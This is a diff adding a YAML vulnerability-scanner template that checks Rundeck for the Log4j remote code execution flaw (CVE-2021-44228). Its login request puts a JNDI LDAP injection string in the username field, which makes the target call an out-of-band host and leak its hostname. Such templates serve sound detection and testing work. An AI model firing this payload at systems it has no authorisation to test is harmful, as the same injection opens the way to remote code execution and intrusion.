@@ -1,0 +1,50 @@
+id: rundeck-log4j-rce
+info:
+  name: Rundeck - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - rundeck
+  - kev
+  - oast
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /j_security_check HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Origin: {{BaseURL}}
+
+    Connection: close
+
+    Referer: {{BaseURL}}/user/login
+
+
+    j_username=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.postdata.{{interactsh-url}}}&j_password=admin
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - '{{BaseURL}}/user/error'
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
